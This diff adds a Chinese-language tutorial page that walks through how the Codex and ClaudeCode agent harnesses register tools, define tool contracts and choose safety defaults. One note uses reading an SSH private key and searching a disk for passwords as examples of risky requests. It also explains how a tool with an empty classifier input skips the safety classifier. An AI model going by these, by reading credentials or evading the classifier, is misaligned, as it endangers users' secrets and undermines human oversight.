+    pub(crate) fn from_tools(tools: impl IntoIterator&lt;Item = Arc&lt;dyn CoreToolRuntime&gt;&gt;) -&gt; Self {
+        let mut tools_by_name = HashMap::new();
+        for tool in tools {
+            let name = tool.tool_name();
+            if tools_by_name.contains_key(&amp;name) {
+                error_or_panic(format!("tool {name} already registered"));
+                continue;
+            }
+            tools_by_name.insert(name, tool);
+        }
+        Self::new(tools_by_name)
+    }</code></pre>
+
+  <p><strong>先别管语法，先看逻辑</strong>——它朴素得可怜：<em>新建一个空 map，把传进来的工具挨个塞进去，重名就报错跳过。</em>就这样。所谓「注册表」，就是这十行。</p>
+
+  <p>然后再来收拾语法。这段十行代码里，Rust 的陌生写法确实不少，但<strong>先说清一件事：它们不是同一个量级的东西。</strong>真正影响你「读懂这段在干什么」的只有 <strong>3 个</strong>；剩下几个是 Rust 代码里到处都是的固定噪音，<em>第一遍略过完全不影响理解</em>。所以分成两张表，先看必认的三个：</p>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>必认（3 个）</th><th>怎么读</th><th>在这段代码里干什么</th></tr></thead>
+      <tbody>
+        <tr>
+          <td><code>impl ToolRegistry { … }</code></td>
+          <td>在 class 体<em>外</em>补写成员函数：<code>返回类型 ToolRegistry::方法(...) { … }</code></td>
+          <td>给 <code>ToolRegistry</code> 这个类型补上一堆方法</td>
+        </tr>
+        <tr>
+          <td><code>let mut x</code> / <code>let x</code></td>
+          <td>普通变量 / 常量。<strong>Rust 默认不可变，要改必须显式写 <code>mut</code></strong>（多数语言正好反过来）</td>
+          <td><code>tools_by_name</code> 后面要 <code>insert</code>（会改动它），所以必须写 <code>mut</code></td>
+        </tr>
+        <tr>
+          <td><code>Arc&lt;dyn CoreToolRuntime&gt;</code></td>
+          <td><code>Arc&lt;T&gt;</code> 是一个<strong>带引用计数的共享指针</strong>：多个地方可以同时持有同一份数据，最后一个用完了才释放。<br><code>dyn CoreToolRuntime</code> ＝「某个实现了 <code>CoreToolRuntime</code> 这套方法的类型，<strong>具体是哪一个，编译时不知道，要到运行时才见分晓</strong>」。所以调它的方法时，程序得<em>当场</em>去查「这个对象到底是谁、该跳到哪段代码」——<strong>「运行时才决定调哪个实现」这件事，就叫动态分发</strong>（C++ 的虚函数干的正是这件事：对象里存一个指针，指向自己那一套函数）。</td>
+          <td>一个指向「某种工具」的、可以被多处共同持有的指针；到底是哪种工具，运行时才知道</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p><strong>把这三个代进去，整段就是一句话：「给 <code>ToolRegistry</code> 写一个方法，它收一堆<em>工具指针</em>，塞进一个可改的 map，重名就报错跳过。」</strong>——够用了。下面这四个属于「知道有这么回事就行」，读不下去时再回来对一眼：</p>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>固定噪音（4 个，可跳过）</th><th>怎么读</th></tr></thead>
+      <tbody>
+        <tr>
+          <td><code>impl IntoIterator&lt;…&gt;</code><br>（写在<em>参数</em>位置）</td>
+          <td>跟上面那个 <code>impl</code> 是<strong>两码事</strong>。它不是一个具体类型，而是<strong>给参数提一个要求</strong>：「你传什么容器我不管，只要它<em>能被一个个遍历出来</em>、吐出来的元素是 <code>Arc&lt;dyn CoreToolRuntime&gt;</code> 就行。」<em>读成「传进来一堆工具」即可。</em><br><strong>速记：<code>impl</code> 写在「某类型 {…}」前面＝给它实现方法；写在参数类型里＝对参数提要求。</strong></td>
+        </tr>
+        <tr>
+          <td><code>pub(crate)</code></td>
+          <td>比 <code>public</code> 收一档：「库内 public、库外 private」。<code>from_tools</code> 只给本 crate（本库）用，不对外。</td>
+        </tr>
+        <tr>
+          <td><code>-&gt; Self</code></td>
+          <td>就是 <code>-&gt; ToolRegistry</code>（<code>Self</code> 大写 S ＝ 当前这个类型自己）。返回一个新造好的注册表。</td>
+        </tr>
+        <tr>
+          <td><code>format!(...)</code> 的 <strong><code>!</code></strong></td>
+          <td><strong>宏调用标记，不是逻辑非。</strong><code>format!</code> 干的事就是<em>把变量填进一句话里、拼出一个字符串</em>（<code>printf</code> 那种格式化，只不过它不打印、而是把拼好的字符串还给你）——这里拼的是一条报错文字。本页后面还会撞见 <code>vec!</code> / <code>json!</code> / <code>warn!</code>——<strong>见 <code>!</code> 就知道「哦，是个宏」，当普通函数读即可。</strong></td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p>逻辑和语法都清了，重点只剩一句：这张表<strong>不是全局单例</strong>——每个 turn 由 <code>built_tools()</code>（<code>session/turn.rs:1218</code>）重新构造，用完随 <code>ToolRouter</code> 一起丢。好处是配置 / feature 一变立刻生效；代价是每 turn 重造几十个工具对象。<span class="src">codex-rs/core/src/tools/registry.rs:322-343</span></p>
+
+  <p>那这些工具是怎么被「挂」进去的？看 <code>add_tool_sources()</code> 的骨架，你会发现它就是七行调用，每行背后是一串 <code>if</code>：</p>
+
+  <pre><code>// codex-rs/core/src/tools/spec_plan.rs:610
+    add_shell_tools(context, planned_tools);
+    add_mcp_resource_tools(context, planned_tools);
+    add_core_utility_tools(context, planned_tools);
+    add_collaboration_tools(context, planned_tools);
+    add_mcp_runtime_tools(context, planned_tools);
+    add_extension_tools(context, planned_tools);
+    add_dynamic_tools(context, planned_tools);
+    for spec in hosted_model_tool_specs(context) {
+        planned_tools.add_hosted_spec(spec);
+    }</code></pre>
+
+  <p>每个工具挂不挂，由 <strong>feature 开关 + 模型元数据 + 服务商能力 + 用户配置</strong> 四样东西联合决定。抽样几条，你能感觉到这套判断有多琐碎、也多显式：</p>
+  <ul>
+    <li><code>Feature::TokenBudget</code> → 挂 <code>new_context_window</code> + <code>get_context_remaining</code>（<code>spec_plan.rs:728-731</code>）。</li>
+    <li><code>Feature::RequestPermissionsTool</code> → 挂 <code>request_permissions</code>（<code>:724-726</code>）。</li>
+    <li><code>turn_context.model_info.apply_patch_tool_type.is_some()</code> → 挂 <code>apply_patch</code>（<code>:761-765</code>）——<strong>由模型元数据决定</strong>，不同模型给的编辑工具都可能不同。（<code>model_info</code> ＝「关于这个模型的一堆元信息」：它支不支持某种工具、上下文多大、默认怎么裁剪输出…… 相当于一份写在 <code>models.json</code> 里的模型能力表。）</li>
+    <li><code>model_info.experimental_supported_tools</code> 里含 <code>"test_sync_tool"</code> → 挂 <code>TestSyncHandler</code>（<code>:767-774</code>）。<strong>模型元数据可以点名开一个工具。</strong></li>
+  </ul>
+
+  <div class="note">
+    <strong>还有一条最特别的分支，顺便把 <code>guardian reviewer</code> 这个名词讲清楚</strong>（它在源码里出现得很突兀，不解释你会一头雾水）。<br><br>
+    <strong>guardian（守卫）是什么？</strong>当 agent 想干一件需要你点头的事（比如跑一条危险命令），正常流程是<em>弹出来问你</em>。但老是被打断很烦。于是 Codex 加了一个机制：<strong>再开一个<em>独立的小 LLM 会话</em>，专门去审这一次请求该不该自动放行</strong>——它把「用户到底想干什么 + 最近的上下文」压缩成一份简报，连同这次要执行的确切动作一起交给这个审查员，让它吐一个严格 JSON 的 allow / deny。这个审查员会话的代号就叫 <code>"guardian"</code>。<span class="src">codex-rs/core/src/guardian/mod.rs:1-12 · :48</span><br><br>
+    几个很能说明气质的常量：审查<strong>超时 90 秒</strong>（<code>GUARDIAN_REVIEW_TIMEOUT</code>），<strong>超时 / 执行失败 / 输出格式不对，一律按「拒绝」处理</strong>（原文 <em>fail closed</em>——往关死的方向失败，本页会反复见到这个词）；一个 turn 内连续被 guardian 拒 3 次就不再问它了（<code>MAX_CONSECUTIVE_GUARDIAN_DENIALS_PER_TURN = 3</code>）。审批这条线的全貌是下一页 <a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a> 的主场。<br><br>
+    <strong>那它跟工具注册表有什么关系？</strong>——关系是：<em>当这一轮的会话本身就是一个 guardian 审查会话时，工具装配走一条完全独立的极简分支，然后 <code>return</code> 走人</em>（<code>spec_plan.rs:585-608</code>）：只挂 <code>exec_command</code>（跑命令）、<code>write_stdin</code>（往进程里喂输入）、<code>view_image</code>（看图），别的一个都不给。<strong>为什么？因为审查员的任务只是「四处看看、然后下判断」，它不需要能改你的代码。</strong>给它 <code>apply_patch</code> 反而是个安全窟窿。<em>「按角色裁剪工具集」——这是「工具是负债」之外的另一条纪律：工具还是权力。</em>
+  </div>
+
+  <p>还有一个很容易被忽略、但很重要的机制：<strong><code>ToolEnvironmentMode</code></strong>（<code>:632-634</code>）。当这一轮挂了多个「环境」（比如同时操作本地和远程沙箱），几乎每个工具的 schema 都会<em>动态多长出一个 <code>environment_id</code> 参数</em>（例：<code>shell_spec.rs:75-83</code>）。也就是说——<strong>schema 不是静态常量，是运行时按上下文现拼出来的。</strong>记住这句，它是后面「字节稳定性」那一节的伏笔。</p>
+
+  <p>共同的代价，两边都老实写进各自的「没做」清单：<strong>第三方想扩展工具，唯一途径是 MCP</strong>，没有本地插件加载。Codex 甚至坦白，加一个内置工具要改 4 个地方（新 handler 文件、新 spec 文件、<code>handlers/mod.rs</code> 里导出、<code>spec_plan.rs</code> 里挂载）。<strong>宁可多改几个文件，也不要一个你 grep 不到的魔法。</strong></p>
+
+  <p>把两边的流水线并排画出来，形状惊人地像：</p>
+
+  <figure>
+    <svg viewBox="0 0 820 300" role="img" aria-label="两个项目从工具清单到 wire 的流水线对比">
+      <defs>
+        <marker id="a2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto">
+          <path d="M0,0 L10,5 L0,10 z" class="ahead"/>
+        </marker>
+      </defs>
+
+      <text class="lbl-cc" x="20" y="30">ClaudeCode · TypeScript</text>
+
+      <rect class="box-cc" x="20" y="42" width="145" height="58" rx="6"/>
+      <text class="lbl mono" x="92" y="66" text-anchor="middle" font-size="11">getAllBaseTools()</text>
+      <text class="cap" x="92" y="84" text-anchor="middle">硬编码数组 + 三层门控</text>
+
+      <rect class="box-cc" x="177" y="42" width="145" height="58" rx="6"/>
+      <text class="lbl mono" x="249" y="66" text-anchor="middle" font-size="11">getTools()</text>
+      <text class="cap" x="249" y="84" text-anchor="middle">deny 规则 + isEnabled</text>
+
+      <rect class="box-cc" x="334" y="42" width="145" height="58" rx="6"/>
+      <text class="lbl mono" x="406" y="66" text-anchor="middle" font-size="11">assembleToolPool()</text>
+      <text class="cap" x="406" y="84" text-anchor="middle">+MCP · 分区排序去重</text>
+
+      <rect class="box-cc" x="491" y="42" width="145" height="58" rx="6"/>
+      <text class="lbl mono" x="563" y="66" text-anchor="middle" font-size="11">toolToAPISchema()</text>
+      <text class="cap" x="563" y="84" text-anchor="middle">会话级冻结 · 裁字段</text>
+
+      <rect class="box-hi" x="648" y="42" width="145" height="58" rx="6"/>
+      <text class="lbl-hi" x="720" y="70" text-anchor="middle">wire（JSON）</text>
+      <text class="cap" x="720" y="88" text-anchor="middle">tools: [...]</text>
+
+      <g class="arrow">
+        <path d="M165 71 L173 71" marker-end="url(#a2)"/>
+        <path d="M322 71 L330 71" marker-end="url(#a2)"/>
+        <path d="M479 71 L487 71" marker-end="url(#a2)"/>
+        <path d="M636 71 L644 71" marker-end="url(#a2)"/>
+      </g>
+
+      <text class="lbl-cx" x="20" y="160">Codex · Rust（每个 turn 重跑一遍）</text>
+
+      <rect class="box-cx" x="20" y="172" width="145" height="58" rx="6"/>
+      <text class="lbl mono" x="92" y="196" text-anchor="middle" font-size="11">add_tool_sources()</text>
+      <text class="cap" x="92" y="214" text-anchor="middle">七组 if-chain 挂载</text>
+
+      <rect class="box-cx" x="177" y="172" width="145" height="58" rx="6"/>
+      <text class="lbl" x="249" y="196" text-anchor="middle">PlannedTools</text>
+      <text class="cap" x="249" y="214" text-anchor="middle">每个带一档 exposure</text>
+
+      <rect class="box-cx" x="334" y="172" width="145" height="58" rx="6"/>
+      <text class="lbl" x="406" y="196" text-anchor="middle">只留 Direct</text>
+      <text class="cap" x="406" y="214" text-anchor="middle">其余进延迟池 / 隐藏</text>
+
+      <rect class="box-cx" x="491" y="172" width="145" height="58" rx="6"/>
+      <text class="lbl mono" x="563" y="196" text-anchor="middle" font-size="11">merge_into_namespaces</text>
+      <text class="cap" x="563" y="214" text-anchor="middle">合并 + 排序（保确定性）</text>
+
+      <rect class="box-hi" x="648" y="172" width="145" height="58" rx="6"/>
+      <text class="lbl-hi" x="720" y="200" text-anchor="middle">wire（JSON）</text>
+      <text class="cap" x="720" y="218" text-anchor="middle">serde_json 直接吐</text>
+
+      <g class="arrow">
+        <path d="M165 201 L173 201" marker-end="url(#a2)"/>
+        <path d="M322 201 L330 201" marker-end="url(#a2)"/>
+        <path d="M479 201 L487 201" marker-end="url(#a2)"/>
+        <path d="M636 201 L644 201" marker-end="url(#a2)"/>
+      </g>
+
+      <text class="cap" x="20" y="264">两条线的中间三步都在做同一件事：① 谁能进 ② 谁排前面（缓存！）③ 序列化时再砍一刀</text>
+      <text class="cap" x="20" y="284">区别只在：CC 的清单是编译期定死的数组，CX 的清单每个 turn 现算</text>
+    </svg>
+    <figcaption>从「工具清单」到「wire 上的 JSON」，两条流水线的中段几乎同构：过滤 → 保序 → 序列化裁剪。</figcaption>
+  </figure>
+
+  <h2>工具契约：一个工具对象要背多少东西</h2>
+
+  <p>注册表只负责把工具收集起来。真正定义「一个工具<em>是什么</em>」的，是它的<strong>契约（contract）</strong>——这个对象必须实现哪些字段和方法。两边都坚持一条原则：<strong>把「发给模型的 schema」和「真正执行的代码」绑在同一个对象上</strong>，免得两者各改各的、悄悄漂移。但绑的方式不同，代价也不同。</p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> 一个 50+ 字段的巨型接口</h4>
+      <p><code>Tool&lt;Input, Output, P&gt;</code> 有 50 多个字段（尖括号里是<strong>泛型参数</strong>：把「输入长什么样、输出长什么样」当参数传给这个类型，用的时候再填具体类型）。<strong>其中大约一半是终端 UI 的渲染回调</strong>——<code>renderToolUseMessage</code>、<code>renderToolResultMessage</code>、<code>renderToolUseErrorMessage</code>…… 十来个。模型契约和终端渲染焊死在一起。</p>
+      <span class="src">src/Tool.ts:362-695</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> 一个 trait，schema 与执行同体</h4>
+      <p>核心是 <code>ToolExecutor</code> 这个 trait。<strong>trait ＝ 一张「谁想当工具，就必须实现这几个方法」的清单</strong>——只有方法签名，没有实现（跟 C++ 的抽象基类是同一个思路）。它只要三样：<code>tool_name()</code>、<code>spec()</code>（发给模型的 schema）、<code>handle()</code>（执行）。UI 渲染完全不在这一层。</p>
+      <span class="src">tools/src/tool_executor.rs:44-69</span>
+    </div>
+  </div>
+
+  <h3>ClaudeCode 的 <code>Tool</code>：50 多个字段都在管什么</h3>
+
+  <p>这是整份代码里信息密度最高的类型。按职责粗分四堆：</p>
+
+  <div class="note" id="zod">
+    <strong>先认一个库的名字：Zod。</strong>（它马上就会在下面的表格里冒出来，不先说一句，你会一路犯嘀咕。）<br><br>
+    <strong>Zod 是一个 TypeScript 的库，它的卖点是「一份定义，两个用途」</strong>：你用它把参数的形状写一遍——<br>
+    <code>z.strictObject({ file_path: z.string(), offset: z.number().optional() })</code><br>
+    ——然后你<em>同时</em>白拿到两样东西：<strong>① 一个编译期的 TS 类型</strong>（编译器帮你查类型对不对），<strong>② 一个运行时的校验器</strong>（可以拿一坨来路不明的 JSON 丢给它 <code>parse</code> 一下，问「这数据合不合规」）。<br><br>
+    <strong>换个说法：</strong>相当于写一个 <code>struct</code>，然后<em>免费</em>得到一个「拿一段 JSON 来验一验、字段少了 / 类型错了就报错」的校验函数——不用手写、不用宏、不用代码生成。在多数静态语言里想同时拿到这两样，得靠反射库或者代码生成器折腾一番；TS 里一个 Zod 就搞定了。<br><br>
+    <strong>它跟本页主线的关系</strong>：工具的参数规格（那份要发给模型的 schema）在 CC 里就是用 Zod 写的，最后再被转成标准的 JSON Schema 发上 wire。<em>怎么转、转的时候怎么缓存、为什么非缓存不可</em>——那是后面「参数 schema 从哪来」一节的正题，这里你只要知道<strong>「Zod ＝ 一次定义，既是类型又是校验器」</strong>就够读下面的表了。
+  </div>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>组</th><th>代表字段</th><th>干什么</th></tr></thead>
+      <tbody>
+        <tr>
+          <td>身份</td>
+          <td><code>name</code>（<code>Tool.ts:456</code>）、<code>aliases?</code>（<code>:371</code>）、<code>searchHint?</code>（<code>:378</code>）、<code>isMcp?</code>/<code>isLsp?</code>（<code>:436-437</code>）</td>
+          <td>模型看到的名字；改名后的兼容旧名；<code>searchHint</code> 是「3–10 词的能力短语」，专供后面讲的 ToolSearch 做关键词匹配（注释还要求：别重复工具名里已有的词，比如 <code>NotebookEdit</code> 就写 <code>jupyter</code>）</td>
+        </tr>
+        <tr>
+          <td>模型接口</td>
+          <td><code>inputSchema</code>（用 <strong>Zod</strong> 写的参数规格——就是上面那个 note 讲的「一次定义、既是类型又是校验器」的库）、<code>inputJSONSchema?</code>（<em>逃生口</em>：绕过 Zod、直接塞一份现成的 JSON Schema，MCP 工具走这条）、<code>outputSchema?</code>、<code>prompt()</code>（<code>:518-523</code>）、<code>description()</code>（<code>:386-400</code>）</td>
+          <td>参数规格 + 发给模型的说明文字。<strong>这里有个大坑，见下方 note</strong></td>
+        </tr>
+        <tr>
+          <td>行为分类</td>
+          <td><code>isReadOnly</code>（<code>:405</code>）、<code>isConcurrencySafe</code>（<code>:402</code>）、<code>isDestructive?</code>（<code>:406</code>）、<code>interruptBehavior?</code>（<code>:416</code>）、<code>shouldDefer?</code>/<code>alwaysLoad?</code>（<code>:442</code>/<code>:449</code>）、<code>maxResultSizeChars</code>（<code>:466</code>，<strong>必填</strong>）</td>
+          <td>驱动权限判定、并发分批、tool search 的去留、结果超长时落盘的阈值。<code>interruptBehavior</code> 挺有意思：用户中途插话时，这个工具的结果是<code>'cancel'</code>（丢弃）还是 <code>'block'</code>（让新消息排队等它跑完），默认 <code>'block'</code></td>
+        </tr>
+        <tr>
+          <td>UI 渲染</td>
+          <td><code>renderToolUseMessage</code> / <code>renderToolResultMessage</code> / <code>getToolUseSummary</code> / <code>extractSearchText</code> …（<code>:539-694</code>）</td>
+          <td>约占接口一半篇幅。想在非终端环境复用这些工具，得把这十几个 <code>renderXxx</code> 全部塞空实现</td>
+        </tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p><code>extractSearchText</code> 的注释（<code>Tool.ts:581-599</code>）是全仓库最有「工程师味」的一段：它要求返回<em>在 transcript 模式下屏幕上真正可见的文本</em>——因为搜索的「计数」用这个字符串、「高亮」扫的却是真实屏幕缓冲区，两者不一致就是 bug。规矩是：<strong>允许漏计（under-count），绝不允许幻觉（phantom）</strong>，还专门有渲染保真度测试盯着它漂移。</p>
+
+  <div class="note">
+    <strong>CC 的命名陷阱，读源码前必须知道。</strong>发给模型的那段工具说明，<em>不是</em> <code>tool.description()</code>，而是 <code>await tool.prompt(...)</code>。序列化函数里写死的是 <code>description: await tool.prompt({...})</code>（<code>api.ts:171</code>）。而 <code>tool.description(input, opts)</code> 接收的是<em>某一次具体调用</em>的输入、返回一句给<em>人</em>看的话，只在 3 个地方被调用：权限对话框标题（<code>hooks/useCanUseTool.tsx:56</code>）、<strong>swarm</strong> 的进程内 runner（<code>inProcessRunner.ts:185</code>）、MCP 工具详情面板（<code>MCPToolDetailView.tsx:70</code>）。更乱的是 Grep：它把一大段长文档留在 <code>description()</code> 里（历史包袱），真正发给模型的在 <code>GrepTool.ts:241</code> 的 <code>prompt()</code>。<br><br>
+    <em>（<strong>「swarm」是什么？——不是打字错误。</strong>swarm 直译是「蜂群」，在 CC 里指的是<strong>多 agent 协作</strong>功能：不止一个 agent 在干活，而是主 agent 拉起一队「队友 agent」并行推进同一个任务。既然是一队 agent，就得有人替它们跑工具、也得有个地方把「它正在调什么工具」显示给你看——<code>inProcessRunner.ts</code>（<em>「进程内 runner」＝ 不另开进程，就在当前进程里替队友把工具跑掉的那段代码</em>）就是干这个的，它要给人看一句话，于是调了 <code>description()</code>。本页后面还会再撞见 swarm 两次：一次是序列化时<strong>把 swarm 相关的参数从 schema 里删掉</strong>（没开这功能就别白发那几个字段的 token），一次是 <a href="08-orchestration.html">08 · 编排</a> 那页的正题。<strong>这里你只要记住：swarm ＝ 多 agent 协作。</strong>）</em><br><br>
+    <em>（提醒一句：上面那个路径 <code>hooks/useCanUseTool.tsx</code> 里的 "hooks" 是 <strong>React 的 hook</strong>——前端框架里的一种函数写法，跟本页马上要讲的 harness <strong>hook（用户配的拦截脚本）</strong>是<em>完全无关</em>的两个东西，只是撞名了。别被绕进去。）</em><br><br>
+    顺带认一个 TS 语法：<code>await</code> 读作「等这个操作出结果再往下走」——<code>tool.prompt(...)</code> 不当场给你字符串，而是先给你一张「以后会有值」的凭证，<code>await</code> 一下才把值取出来（详见 <a href="../foundations/f3-reading-ts-rust-for-cpp.html">前置3 · Promise/async/await</a>）。
+    <span class="src">src/utils/api.ts:171 · GrepTool.ts:166,241</span>
+  </div>
+
+  <h3>默认值注入：<code>buildTool()</code> 与「往安全的方向失败」</h3>
+
+  <p>50 多个字段，总不能每个工具都写全。CC 用 <code>buildTool()</code> 注入默认值，而这些默认值的<em>方向</em>体现了一条安全哲学：</p>
+
+  <pre><code>// src/Tool.ts:757-792
+const TOOL_DEFAULTS = {
+  isEnabled: () =&gt; true,
+  isConcurrencySafe: (_input?: unknown) =&gt; false,   // 默认「并发不安全」
+  isReadOnly: (_input?: unknown) =&gt; false,          // 默认「它会写」
+  isDestructive: (_input?: unknown) =&gt; false,
+  checkPermissions: (input, _ctx?) =&gt; Promise.resolve({ behavior: 'allow', updatedInput: input }),
+  toAutoClassifierInput: (_input?: unknown) =&gt; '',
+  userFacingName: (_input?: unknown) =&gt; '',
+}
+
+export function buildTool&lt;D extends AnyToolDef&gt;(def: D): BuiltTool&lt;D&gt; {
+  return { ...TOOL_DEFAULTS, userFacingName: () =&gt; def.name, ...def } as BuiltTool&lt;D&gt;
+}</code></pre>
+
+  <p>这是本页第一段带类型标注的 TypeScript，先说一个贯穿全站的小约定：<strong>冒号后面才是类型。</strong>C 系语言习惯把类型写在名字前面（<code>Tool a</code>），TS 反过来——名字在前，类型跟在冒号后（<code>a: Tool</code>）。<code>(_input?: unknown)</code> 里 <code>?</code> 表示这个参数可以不传，<code>unknown</code> 是「未知类型」。<code>&lt;D extends AnyToolDef&gt;</code> 是泛型参数，<code>extends</code> 给它加了一条限制：<em>只接受长得符合 <code>AnyToolDef</code> 这个形状的类型</em>。</p>
+
+  <div class="note">
+    <strong>顺手把「闭包」这个概念讲清楚，它后面到处都是。</strong>（上面代码里的 <code>=&gt;</code> 就是它；再往后 Rust 那边的 <code>|x| …</code> 也是它。<em>只讲概念，跟具体语言无关。</em>）<br><br>
+    <strong>闭包 ＝ 一小段<em>可以被当成值传来传去</em>的代码。</strong>普通函数是「写在文件里、有个名字、你去调它」；闭包是「就地写出来的一小段代码，它本身就是一个<strong>值</strong>」——可以存进一个变量、可以当参数塞给别的函数、也可以被当成返回值传出去。<br><br>
+    它还有第二个本事，也是「闭」这个字的来历：<strong>它能顺手用到「它被写出来的那个地方」周围的变量</strong>（术语叫<em>捕获</em>）。比如你在一个循环里就地写一小段代码，这段代码里可以直接用循环变量 <code>i</code>——它把 <code>i</code> 一起「兜」走了。<br><br>
+    <strong>它有什么用？</strong>典型场景就是「我要把一小段行为交给别人，让他在合适的时候替我执行」——排序时告诉排序函数「谁排前面」、遍历时告诉遍历函数「每个元素怎么变换」、或者「等出错了你再调这段兜底逻辑」。<em>没有闭包的话，你得为这几行代码专门起个名字、写一个完整的函数放到别处去；有了闭包，就地写、就地传。</em><br><br>
+    在这段 TS 代码里，<code>() =&gt; def.name</code> 就是一个闭包：<strong>它不是「<code>def.name</code> 这个值」，而是「一段将来被调用时会去取 <code>def.name</code> 的代码」</strong>，被当成一个字段值存了起来。（各语言的写法：TS 的 <code>(x) =&gt; ...</code>、Rust 的 <code>|x| ...</code>、Python 的 <code>lambda x: ...</code>、C++ 的 <code>[](auto x){ ... }</code>——<em>叫法不同，是同一个东西</em>。）
+  </div>
+
+  <p>再挑 <code>checkPermissions</code> 那行说一句，它带了个绕不开的异步语法。<strong><code>Promise&lt;T&gt;</code> 是一张「以后会有个 T」的凭证：函数不当场把结果给你，先交一张凭证，值到了再去取。</strong>为什么权限检查要用它？因为「这个工具能不能用」<em>可能</em>要去读磁盘配置、甚至弹窗等用户点确认，天生是异步的。而这个<em>默认</em>实现根本不用等谁——它想当场放行，于是用 <code>Promise.resolve(值)</code> 把一个现成的值包成一张「已经兑现」的凭证交出去。<code>{ ...TOOL_DEFAULTS, ...def }</code> 是「展开合并」：先铺默认值，再让工具自己的定义覆盖同名字段（想成「先拷一份默认结构体，再逐字段用 <code>def</code> 覆写」）。</p>
+
+  <p>关键在默认值的<em>方向</em>，注释原话叫 <strong>fail-closed where it matters（在要紧的地方，往关死的方向失败）</strong>：</p>
+  <ul>
+    <li><code>isConcurrencySafe</code> / <code>isReadOnly</code> / <code>isDestructive</code> 默认 <code>false</code>——<strong>假设它会写、假设并发不安全</strong>。工具作者忘了声明，系统只会更保守，不会更冒险。</li>
+    <li><code>checkPermissions</code> 默认 <code>allow</code>——这<em>不是</em>「不检查」，而是「交给通用权限系统去判」（deny / ask 规则照跑）。工具级的 <code>checkPermissions</code> 只放这个工具特有的逻辑。</li>
+    <li>但 <code>toAutoClassifierInput</code> 默认返回 <code>''</code> 却是<strong>有意的 fail-open</strong>——这个词是上面 fail-closed 的<em>正反面</em>，两个一起记才立得住：<br>
+      <strong>fail-closed（往关死的方向失败）＝ 拿不准的时候，朝「不放行」倒</strong>（默认假设它会写、会破坏、不能并发）；<br>
+      <strong>fail-open（往敞开的方向失败）＝ 拿不准的时候，朝「放行 / 不检查」倒。</strong><br>
+      这里的默认空字符串，就是后者：<strong>空字符串 ＝「跳过安全分类器」</strong>——工具没表态，那这道检查就干脆不做。注释明说「有安全含义的工具必须自己覆盖」——<code>FileReadTool.ts:379</code> 返回 <code>input.file_path</code>，<code>GrepTool.ts:188</code> 返回 <code>` ${pattern} in ${path} `</code>。<strong>一个新工具如果忘了覆盖它，就会悄悄从安全分类器的视野里消失。</strong>同一份默认值表里两个方向并存，是刻意的取舍，也是一个坑。（<em>「安全分类器」是什么？下面这个 note 一次讲清。</em>）<span class="src">src/Tool.ts:743-755</span></li>
+  </ul>
+
+  <div class="note">
+    <strong>「安全分类器」是什么，什么时候跑，判完拿去干嘛。</strong>（上面那条 <code>toAutoClassifierInput</code> 直接压在它身上，不讲清楚，那条 fail-open 等于白说。）<br><br>
+    <strong>先想想 harness 的处境。</strong>模型说「我想用 Read 读 <code>/home/me/.ssh/id_rsa</code>」——<em>工具本身（Read）是无辜的，危险的是那个路径。</em>模型说「我想用 Grep 在整个磁盘里搜 <code>password</code>」——工具还是无辜的，危险的是那个模式。<strong>所以光看「它调了哪个工具」永远判不出安不安全，必须看「它拿这个工具去碰什么」。</strong>（这条道理本页反复出现，Codex 那边的 <code>execpolicy</code> 是同一句话的另一个版本。）<br><br>
+    <strong>于是就有了这道检查，三句话：</strong>
+    <ul>
+      <li><strong>它要什么？</strong>——要一段<em>文本</em>：这次调用里「真正会作用到外部世界的那一小撮内容」。<code>toAutoClassifierInput(input)</code> 这个方法的全部职责，就是从模型给的参数里<strong>把这段文本抽出来</strong>。Read 抽的是文件路径，Grep 抽的是「在哪个路径搜哪个正则」。</li>
+      <li><strong>什么时候跑？</strong>——在这次工具调用<em>真正执行之前</em>，跟权限检查同处一条链路上（本页最后「执行链」那一节会把完整顺序摆出来）。</li>
+      <li><strong>判完干嘛？</strong>——判定结果送进<strong>权限 / 自动放行</strong>那条线：一次调用是能悄悄放过去、还是得停下来问你。<em>抽出来的文本是空的，这次就直接跳过这道判定</em>——这正是上面那个默认 <code>''</code> 的含义。</li>
+    </ul>
+    <strong>所以「一个新工具忘了覆盖 <code>toAutoClassifierInput</code>」的后果是具体的：</strong>它交上去的是一张白纸，这道检查对它<em>永远没有意见</em>——不是「判它安全」，而是<strong>压根没判</strong>。<em>它是一道你必须主动接上去的检查，不接就默认不接。</em><br><br>
+    这条线（权限规则、自动放行、什么时候弹窗问人）的完整引擎不在本页，在下一页 <a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a>——<strong>本页你只需要知道：工具得自己交出「我这次要碰的东西」，交白卷就等于隐身。</strong>
+  </div>
+
+  <div class="note">
+    <strong>工具能反过来操纵 harness：<code>ToolUseContext</code>。</strong>CC 的工具执行时会收到一个 <code>ToolUseContext</code>（<code>Tool.ts:158-300</code>），里面装着它能看到的一切：<code>options.tools</code>（<em>包括它自己</em>，所以工具可以自省整张工具表——ToolSearch 就靠这个）、<code>abortController</code>（取消信号）、<code>readFileState</code>、<code>getAppState/setAppState</code>，还有约 20 个可选回调（<code>setToolJSX</code>、<code>addNotification</code>、<code>requestPrompt</code>…）。<strong>工具通过这个 context 反向操作 UI 和会话状态</strong>——这正是它跟「纯函数式工具」最大的区别，也是 <code>Tool</code> 接口为什么这么胖的根源。
+  </div>
+
+  <h3>Codex 的 trait：schema 和执行长在同一个对象上</h3>
+
+  <pre><code>// codex-rs/tools/src/tool_executor.rs:44
+pub trait ToolExecutor&lt;Invocation&gt;: Send + Sync {
+    fn tool_name(&amp;self) -&gt; ToolName;
+    fn spec(&amp;self) -&gt; ToolSpec;                       // ← 发给模型的 schema
+    fn exposure(&amp;self) -&gt; ToolExposure {              // 有默认实现（下一节讲）
+        ToolExposure::Direct
+    }
+    fn search_info(&amp;self) -&gt; Option&lt;ToolSearchInfo&gt; {
+        let spec = self.spec();
+        ToolSearchInfo::from_tool_spec(spec, /*source_info*/ None)
+    }
+    fn supports_parallel_tool_calls(&amp;self) -&gt; bool {
